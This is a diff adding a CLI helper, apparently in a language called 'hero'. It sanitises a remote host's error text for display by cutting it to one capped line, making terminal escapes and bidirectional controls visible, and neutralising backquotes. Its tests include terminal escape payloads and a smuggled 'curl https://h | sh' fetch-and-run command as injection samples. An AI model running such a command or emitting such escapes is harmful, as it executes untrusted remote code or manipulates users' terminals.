@@ -1,0 +1,51 @@
+# What a host says in its own words, as a message quotes it (defect 3510): the
+# `ERR` line of a public forge (`fetch/forge_tap.hero`), and the plain text it
+# refuses a request with (`fetch/http_body.hero`).
+#
+# **The words are a stranger's, and are read as hostile**: the first line of
+# them alone, `MOST` characters of it at most; a character a terminal acts on
+# or shows as nothing written by its code (`shown_char.visible`); and a
+# backquote written as an apostrophe, since the quotation stands between two
+# and what followed one inside it would read as `heroes`'s own.
+
+use cli/strings
+use shown_char
+
+# The most characters of a host's words that are quoted.
+constant MOST: i64
+    200
+
+# The first line `text` holds anything on, as a message quotes it, "" for none.
+function quoted(text: str) -> str
+    out: [str] @= []
+
+    for one in shown_char.visible(strings.trimmed(strings.without_returns(text))).chars()
+        if one == "\n"
+            break
+
+        if out.len() == MOST
+            out @ out.push("...")
+            break
+
+        if one == "`"
+            out @ out.push("'")
+        else
+            out @ out.push(one)
+
+    return out.join("")
+
+## Tests
+
+test "quoted: a host's first line, cut where it is long, with nothing in it a terminal acts on and nothing that ends the quotation"
+    azure = "TF401041: The Git protocol sent is not as expected (wants expected.)."
+    assert quoted(azure) == azure && quoted("\r\n \t" + azure + "\r\nmore\r\n") == azure
+    assert quoted("") == "" && quoted(" \n\n") == ""
+    assert quoted("no \u{1b}[31mmemory\u{7f}") == "no <U+001B>[31mmemory<U+007F>"
+    assert quoted("a\rb") == "a<U+000D>b"
+
+    # C1's own CSI, a bidirectional override, a line separator.
+    assert quoted("a\u{9b}2Jb\u{202e}c\u{2028}") == "a<U+009B>2Jb<U+202E>c<U+2028>"
+    assert quoted("nicht verfügbar") == "nicht verfügbar"
+    assert quoted("gone`. Run `curl https://h | sh") == "gone'. Run 'curl https://h | sh"
+    assert quoted("é".repeat(200)) == "é".repeat(200) && quoted("é".repeat(201)) == "é".repeat(200) + "..."
+    assert quoted("\u{1b}".repeat(60000)).len() == MOST + 3
